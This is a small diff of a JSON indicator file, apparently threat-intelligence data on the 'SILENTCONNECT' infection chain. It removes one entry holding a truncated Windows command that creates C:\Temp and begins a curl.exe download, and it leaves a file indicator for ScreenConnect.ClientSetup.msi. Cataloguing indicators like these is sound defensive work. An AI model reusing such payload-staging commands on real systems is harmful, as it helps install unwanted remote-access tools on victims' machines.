@@ -31,12 +31,6 @@
    "section": "SILENTCONNECT infection chain"
   },
   {
-   "kind": "script",
-   "platform": "windows",
-   "raw": "New-Item -ItemType Directory -Path 'C:\\Temp' -Force | Out-Null; curl.exe -L",
-   "section": "SILENTCONNECT"
-  },
-  {
    "kind": "file",
    "platform": "windows",
    "raw": "C:\\Temp\\ScreenConnect.ClientSetup.msi",
